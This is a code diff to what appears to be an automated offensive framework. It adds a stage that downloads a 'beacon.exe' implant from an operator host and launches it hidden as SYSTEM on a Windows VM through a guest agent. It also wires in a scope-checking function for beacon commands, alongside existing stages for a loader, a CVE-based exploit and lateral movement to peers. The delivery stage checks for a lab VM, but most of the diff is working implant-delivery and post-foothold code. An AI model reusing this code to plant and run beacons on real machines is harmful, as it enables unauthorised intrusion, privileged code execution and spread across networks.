@@ -201,11 +201,12 @@ def _beacon_checkin(
     except Exception:
         pass
     try:
-        client_id = beacon_for_target(target, config=cfg, payload=payload)
+        found = beacon_for_target(target, config=cfg, payload=payload)
     except Exception:
         return "", ""
-    if not client_id or (expected and client_id != expected):
+    if not found:
         return "", ""
+    client_id = found
     stamp = ""
     try:
         history = read_records(client_id, config=history_cfg)
@@ -655,6 +656,36 @@ def _handoff_worker(
             tlog(f"[handoff] beacon {client_id} checked in on {target}; starting beacon_loop")
             config = BeaconLoopConfig(client_id=client_id, goal=POST_FOOTHOLD_GOAL, rounds=rounds)
 
+            def _authorize_beacon_command(command: str) -> str:
+                """Scope-gate a beacon-loop command against the payload scope."""
+                try:
+                    from cli.scope_guard import (
+                        ScopeMode,
+                        normalize_scope,
+                        target_in_deny,
+                        target_in_scope,
+                    )
+                    from core.command_scope import command_scope_refusal
+                    from core.config import load_payload
+
+                    payload = load_payload() or {}
+                    mode = ScopeMode.from_value(payload.get("scope_enforcement"))
+                    scope = normalize_scope(payload.get("scope"))
+                    deny = normalize_scope(payload.get("scope_deny"))
+                    if mode is ScopeMode.OFF or (not scope and not deny):
+                        return ""
+
+                    def _check_host(host: str) -> str:
+                        if deny and target_in_deny(host, deny):
+                            return f"scope denied: {host}"
+                        if scope and not target_in_scope(host, scope):
+                            return f"scope {host} not authorized"
+                        return ""
+
+                    return command_scope_refusal(command, _check_host, lambda _network: "")
+                except Exception as exc:
+                    return f"scope check unavailable: {exc}"[:300]
+
             def run_lateral(peers: list[str], options: dict) -> None:
                 """Run the operator-side lateral chain for every discovered peer."""
                 from modules.loop import beacon_pivot
@@ -673,6 +704,7 @@ def _handoff_worker(
                 log=tlog,
                 sessions_dir=sessions_dir,
                 lateral_runner=run_lateral,
+                authorize=_authorize_beacon_command,
             )
             write_report(report, sessions_dir=sessions_dir)
             tlog(f"[handoff] beacon_loop finished for {client_id} verdict={report.verdict}")
@@ -1731,6 +1763,82 @@ def _deploy_windows_beacon_only(
     return True
 
 
+def _deploy_windows_beacon_agent(
+    payload: dict,
+    tlog: Callable[[str], None],
+    sessions_dir: Path,
+    target: str,
+    client_id: str = "",
+) -> bool:
+    """Deliver the verified ``/s/beacon.exe`` through the WinBox guest agent.
+
+    The CompressLoader stub does not reliably reflect the stage-2 beacon on
+    the Win11 lab, but the standalone ``/s/beacon.exe`` is a working beacon
+    (verified polling + config fetch). This stage copies it to the
+    VirtIO-FS share under the expected client id (the beacon derives its id
+    from its filename) and starts it as SYSTEM via the guest agent, with no
+    WinRM dependency.
+
+    Args:
+        payload: Live payload mapping.
+        tlog: Log callback.
+        sessions_dir: Sessions directory.
+        target: Victim address.
+        client_id: Expected client id (also the executable stem).
+
+    Returns:
+        True when the guest agent launched the beacon, False otherwise.
+    """
+    import urllib.request
+
+    from modules import winbox_gym
+
+    status = winbox_gym.vm_status() or {}
+    if str(status.get("ip", "") or "") != target:
+        return False
+    lhost = _stage_host(payload, target)
+    http_port = str(payload.get("http_port", 8080) or 8080)
+    if not lhost:
+        return False
+    expected = str(client_id or _handoff_client_id(target)).strip()
+    if not expected:
+        return False
+    share = Path.home() / ".winbox" / "shared"
+    if not share.is_dir():
+        tlog("[handoff] guest-agent beacon: winbox share dir not found")
+        return False
+    dest = share / f"{_sanitize_filename(expected)}.exe"
+    url = f"http://{lhost}:{http_port}/s/beacon.exe"
+    try:
+        with urllib.request.urlopen(url, timeout=20) as response:
+            data = response.read()
+        dest.write_bytes(data)
+    except Exception as exc:
+        tlog(f"[handoff] guest-agent beacon fetch failed: {exc}")
+        return False
+    if not dest.is_file() or dest.stat().st_size <= 0:
+        tlog("[handoff] guest-agent beacon file empty")
+        return False
+    guest_path = f"Z:\\{dest.name}"
+    result = winbox_gym.run_cli(
+        [
+            "exec",
+            "--timeout",
+            "120",
+            "powershell",
+            "-NoProfile",
+            "-Command",
+            f"Start-Process -FilePath '{guest_path}' -WindowStyle Hidden",
+        ],
+        timeout=180,
+    )
+    if not result.get("ok"):
+        tlog(f"[handoff] guest-agent beacon launch failed: {str(result.get('output'))[-200:]}")
+        return False
+    tlog(f"[handoff] guest-agent beacon started as SYSTEM: {guest_path} (client={expected})")
+    return True
+
+
 def _deliver_windows_beacon(
     payload: dict,
     tlog: Callable[[str], None],
@@ -1751,6 +1859,7 @@ def _deliver_windows_beacon(
         The live client id, or an empty string when every stage failed.
     """
     stages: tuple[tuple[str, Callable[..., bool]], ...] = (
+        ("agent_beacon", _deploy_windows_beacon_agent),
         ("compressloader", _deploy_windows_loader),
         ("CVE-2022-22077", _deploy_windows_cve22077),
         ("beacon.exe", _deploy_windows_beacon_only),
@@ -1767,7 +1876,7 @@ def _deliver_windows_beacon(
         if not launched:
             tlog(f"[handoff] {name} delivery did not launch")
             continue
-        if name == "beacon.exe":
+        if name in ("beacon.exe", "agent_beacon"):
             stage_wait = wait_s
         elif name == "compressloader":
             stage_wait = min(wait_s, _COMPRESSLOADER_CHECKIN_WAIT_S)
